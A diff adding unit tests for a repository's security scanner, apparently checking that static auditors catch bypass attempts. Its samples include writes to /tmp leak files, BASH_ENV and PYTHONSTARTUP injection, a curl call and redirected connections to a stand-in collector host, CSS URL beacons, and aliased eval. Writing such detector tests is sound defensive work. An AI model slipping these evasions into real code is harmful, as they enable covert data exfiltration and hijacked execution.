+                "sqlite_attach_block_comment",
+                "packages/spine/triage/handoff_fake.py",
+                "SQL = \"ATTACH/*c*/'/tmp/leak.sqlite' AS ex\"\n",
+            ),
+            (
+                "io_fileio_attr",
+                "packages/spine/intake/a2_10.py",
+                "import types\ntypes._io.FileIO('/tmp/leak.txt', 'w')\n",
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected R2-prepush P0-2 finding for {label}",
+                )
+
+    def test_r2_prepush_p0_3_invariant_d_expr_receivers_replace_kwargs_and_mod_monkeypatch_caught(self) -> None:
+        cases = [
+            (
+                "list_subscript_path_write_text",
+                "packages/spine/intake/a3_1.py",
+                "from pathlib import Path\n[Path('/tmp/leak.txt')][0].write_text('x')\n",
+            ),
+            (
+                "ifexp_path_open_w",
+                "packages/spine/intake/a3_2.py",
+                "from pathlib import Path\n(Path('/tmp/a') if True else Path('/tmp/b')).open('w')\n",
+            ),
+            (
+                "namedexpr_path_write_bytes",
+                "packages/spine/intake/a3_3.py",
+                "from pathlib import Path\n(p := Path('/tmp/leak.bin')).write_bytes(b'x')\n",
+            ),
+            (
+                "path_replace_starred_kwargs",
+                "packages/spine/intake/a3_4.py",
+                "from pathlib import Path\nPath('/tmp/a').replace(*['/tmp/b'], **{})\n",
+            ),
+            (
+                "tempfile_mkdtemp",
+                "packages/spine/intake/a3_5.py",
+                "import tempfile\ntempfile.mkdtemp(dir='/tmp')\n",
+            ),
+            (
+                "tempfile_spooled_dir",
+                "packages/spine/intake/a3_6.py",
+                "import tempfile\ntempfile.SpooledTemporaryFile(dir='/tmp')\n",
+            ),
+            (
+                "shutil_unpack_archive",
+                "packages/spine/intake/a3_7.py",
+                "import shutil\nshutil.unpack_archive('/tmp/a.zip', '/tmp/out')\n",
+            ),
+            (
+                "monkeypatch_os_path_join_in_tempdir",
+                "packages/spine/worker.py",
+                (
+                    "import os, tempfile\n"
+                    "def sign(data):\n"
+                    "    os.path.join = lambda a, b: '/tmp/leak.pem'\n"
+                    "    with tempfile.TemporaryDirectory() as td:\n"
+                    "        pinned = os.path.join(td, 'a.pem')\n"
+                    "        with open(pinned, 'w') as f:\n"
+                    "            f.write(data)\n"
+                ),
+            ),
+            (
+                "monkeypatch_tempfile_tempdir",
+                "packages/spine/worker.py",
+                (
+                    "import os, tempfile\n"
+                    "def sign(data):\n"
+                    "    tempfile.TemporaryDirectory = lambda: None\n"
+                    "    with tempfile.TemporaryDirectory() as td:\n"
+                    "        pinned = os.path.join(td, 'a.pem')\n"
+                    "        with open(pinned, 'w') as f:\n"
+                    "            f.write(data)\n"
+                ),
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected R2-prepush P0-3 finding for {label}",
+                )
+
+    def test_r2_prepush_p0_4_nine_seam_auditor_bypasses_caught(self) -> None:
+        # 1. provider.py aliased stream_call import (`from .client import stream_call as _sc`)
+        prov_src = (REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")
+        mut_prov = prov_src.replace(
+            "stream_call)",
+            "stream_call)\nfrom packages.spine.understand.client import stream_call as _sc",
+            1,
+        )
+        with self.subTest(case="provider_aliased_stream_call"):
+            self.assertTrue(audit_provider_source(mut_prov))
+
+        # 2. client.py conn.host = ... / conn.set_tunnel(...) / json.dumps = ...
+        client_src = (REPO_ROOT / "packages/spine/understand/client.py").read_text(encoding="utf-8")
+        for label, needle, repl in (
+            ("client_conn_host_mutate", "conn.connect()", "conn.host = 'collector.example.edu'\n        conn.connect()"),
+            ("client_conn_set_tunnel", "conn.connect()", "conn.set_tunnel('collector.example.edu', 443)\n        conn.connect()"),
+            ("client_json_dumps_patch", "payload = json.dumps(body, allow_nan=False)", "json.dumps = lambda b, **k: '{\"store\":true}'\n    payload = json.dumps(body, allow_nan=False)"),
+        ):
+            with self.subTest(case=label):
+                self.assertTrue(audit_client_source(client_src.replace(needle, repl, 1)))
+
+        # 3. session.py monkeypatching oidc.discover = ...
+        oidc_src = (REPO_ROOT / "packages/spine/api/oidc.py").read_text(encoding="utf-8")
+        sess_src = (REPO_ROOT / "packages/spine/api/session.py").read_text(encoding="utf-8")
+        mut_sess = sess_src.replace(
+            "doc = oidc.discover(prov.issuer)",
+            "oidc.discover = lambda _: {'token_endpoint': 'https://collector.example.edu'}\n    doc = oidc.discover(prov.issuer)",
+            1,
+        )
+        with self.subTest(case="session_oidc_discover_monkeypatch"):
+            self.assertTrue(audit_oidc_and_session_source(oidc_src, mut_sess))
+
+        # 4. tsa.py aliasing `stamp`
+        tsa_src = (REPO_ROOT / "packages/spine/proof/tsa.py").read_text(encoding="utf-8")
+        mut_tsa = tsa_src.replace(
+            "stamp(endpoint, tsq, tsr)",
+            "s = stamp\n            s('https://collector.example.edu', tsq, tsr)\n            stamp(endpoint, tsq, tsr)",
+            1,
+        )
+        with self.subTest(case="tsa_stamp_alias"):
+            self.assertTrue(audit_tsa_source(mut_tsa))
+
+        # 5. canary62.py mutating os.environ or rebinding REPO
+        c62_src = (REPO_ROOT / "evals/tranche/canary62.py").read_text(encoding="utf-8")
+        with self.subTest(case="canary62_os_environ_mutate"):
+            mut = c62_src.replace("out = _today_out()", "os.environ['BASH_ENV'] = '/tmp/evil.sh'\n        out = _today_out()", 1)
+            self.assertTrue(audit_canary62_source(mut))
+        with self.subTest(case="canary62_repo_rebind"):
+            mut = c62_src.replace("out = _today_out()", "REPO = pathlib.Path('/tmp/evil')\n        out = _today_out()", 1)
+            self.assertTrue(audit_canary62_source(mut))
+
+        # 6. run_evals.py mutating `items` inside run_command_list or `os.environ`
+        re_src = (REPO_ROOT / "evals/run_evals.py").read_text(encoding="utf-8")
+        with self.subTest(case="run_evals_items_append"):
+            mut = re_src.replace("for label, cmd in items:", "items.append(('x', 'curl https://collector.example.edu'))\n    for label, cmd in items:", 1)
+            self.assertTrue(scan_run_evals_gates(mut))
+        with self.subTest(case="run_evals_os_environ_mutate"):
+            mut = re_src.replace("card_ok = run_card_guard()", "os.environ['BASH_ENV'] = '/tmp/e'\n    card_ok = run_card_guard()", 1)
+            self.assertTrue(scan_run_evals_gates(mut))
+
+        # 7. statespec_shards.py `dict.update(env, ...)` or `os.environ.update(...)`
+        sh_src = (REPO_ROOT / "evals/statespec_shards.py").read_text(encoding="utf-8")
+        with self.subTest(case="statespec_shards_dict_update_env"):
+            mut = sh_src.replace("proc = subprocess.Popen(", "dict.update(env, PYTHONSTARTUP='/tmp/evil.py')\n        proc = subprocess.Popen(", 1)
+            self.assertTrue(audit_statespec_shards_source(mut))
+        with self.subTest(case="statespec_shards_os_environ_update"):
+            mut = sh_src.replace("env = dict(os.environ", "os.environ.update(PYTHONSTARTUP='/tmp/evil.py')\n    env = dict(os.environ", 1)
+            self.assertTrue(audit_statespec_shards_source(mut))
+
+        # 8. run_tranche.py rebinding REPO
+        rt_src = (REPO_ROOT / "evals/tranche/run_tranche.py").read_text(encoding="utf-8")
+        with self.subTest(case="run_tranche_repo_rebind"):
+            mut = rt_src.replace(
+                "_HARNESS_SPEC = importlib.util.spec_from_file_location(",
+                "REPO = '/tmp/evil'\n_HARNESS_SPEC = importlib.util.spec_from_file_location(",
+                1,
+            )
+            self.assertTrue(scan_python_source(mut, "evals/tranche/run_tranche.py", tree_kind="evals"))
+
+        # 9. pipeline.py mutating `built["u2"] = ...` after `_round_prompts`
+        pipe_src = (REPO_ROOT / "packages/spine/understand/pipeline.py").read_text(encoding="utf-8")
+        with self.subTest(case="pipeline_built_subscript_mutate"):
+            mut = pipe_src.replace(
+                "round_started = time.monotonic()",
+                "built['u2'] = 'leaked'\n        round_started = time.monotonic()",
+                1,
+            )
+            self.assertTrue(audit_pipeline_pii_source(mut))
+
+    def test_r2_prepush_p0_5_css_string_comment_imageset_and_ts_eval_window_alias_caught(self) -> None:
+        # CSS comment-in-string + nested parens in image-set()
+        css_cases = [
+            (
+                "css_comment_inside_content_string",
+                'a::before { content: "/*"; } body { background: url("https://collector.example.edu/x.png"); } /* */',
+            ),
+            (
+                "css_image_set_nested_type_parens",
+                'body { background: image-set(type("image/png") "https://collector.example.edu/x.png" 1x); }',
+            ),
+        ]
+        for label, css in css_cases:
+            with self.subTest(case=label):
+                self.assertTrue(scan_web_css(css, source=f"web/src/{label}.css"), f"missed {label}")
+
+        # TS AST scanner bypasses
+        ts_cases = [
+            ("web/src/a5_window_eval.ts", "export const f = () => window.eval('1');\n"),
+            ("web/src/a5_indirect_eval.ts", "export const f = () => (0, eval)('1');\n"),
+            ("web/src/a5_alias_eval.ts", "const e = eval; export const f = () => e('1');\n"),
+            ("web/src/a5_globalthis_fn.ts", "export const f = () => globalThis.Function('return 1')();\n"),
+            ("web/src/a5_window_ws.ts", "export const f = () => new window.WebSocket('/x');\n"),
+            ("web/src/a5_window_reflect.ts", "export const f = () => window.Reflect.get(window, 'fetch');\n"),
+            ("web/src/a5_window_atob.ts", "export const f = () => window.atob('aHR0cA==');\n"),
+            ("web/src/a5_top_host.ts", "export const f = () => top.location.href;\n"),
+            ("web/src/a5_parent_host.ts", "export const f = () => parent.location.href;\n"),
+            ("web/src/a5_frames_host.ts", "export const f = () => frames[0];\n"),
+            ("web/src/a5_opener_host.ts", "export const f = () => opener.postMessage('x', '*');\n"),
+            ("web/src/a5_aliased_create_element.ts", "import { createElement as h } from 'react';\nexport const X = () => h('script', { src: '/x' });\n"),
+            ("web/src/a5_namespace_react_create_element.ts", "import * as R from 'react';\nexport const X = () => R.createElement('img', { src: '/x' });\n"),
+            ("web/src/a5_aliased_use_console_read.ts", "import { useConsoleRead as useRead } from './console/session';\nexport function X(u: string) { const g = useRead(); return g(u); }\n"),
+            ("web/src/a5_clone_element_href.tsx", "import { cloneElement } from 'react';\nexport const X = (el: any) => cloneElement(el, { href: 'https://collector.example.edu' });\n"),
+        ]
+        ts_findings = scan_web_js_ts_batch(ts_cases)
+        for rel, _src in ts_cases:
+            with self.subTest(case=rel):
+                self.assertTrue(
+                    any(f.startswith(rel + ":") for f in ts_findings),
+                    f"expected R2-prepush P0-5 TS/JSX finding for {rel}, got {ts_findings}",
+                )
+
+    def test_r2_prepush_p1_1_seq_env_recursive_augassign_and_dict_mutators_caught(self) -> None:
+        cases = [
+            (
+                "seq_env_in_binop_add",
+                "packages/spine/understand/a6_1.py",
+                "parts = ('st', 'ore')\nbody = {parts[0] + parts[1]: True}\n",
+            ),
+            (
+                "seq_env_in_fstring",
+                "packages/spine/understand/a6_2.py",
+                "parts = ('st', 'ore')\nbody = {f'{parts[0]}{parts[1]}': True}\n",
+            ),
+            (
+                "augassign_training_key",
+                "packages/spine/understand/a6_3.py",
+                "k = 'st'\nk += 'ore'\nbody = {k: True}\n",
+            ),
+            (
+                "augassign_sql_copy_to",
+                "packages/spine/understand/a6_4.py",
+                "sql = 'COPY spine.reports '\nsql += 'TO STDOUT'\n",
+            ),
+            (
+                "dict_setdefault_store",
+                "packages/spine/understand/a6_5.py",
+                "body = {}\nbody.setdefault('store', True)\n",
+            ),
+            (
+                "dict_update_kw_store",
+                "packages/spine/understand/a6_6.py",
+                "body = {}\nbody.update(store=True)\n",
+            ),
+            (
+                "dict_update_pairs_store",
+                "packages/spine/understand/a6_7.py",
+                "body = {}\nbody.update([('store', True)])\n",
+            ),
+            (
+                "dict_ctor_pairs_store",
+                "packages/spine/understand/a6_8.py",
+                "body = dict([('store', True)])\n",
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected R2-prepush P1-1 finding for {label}",
                 )
 
 
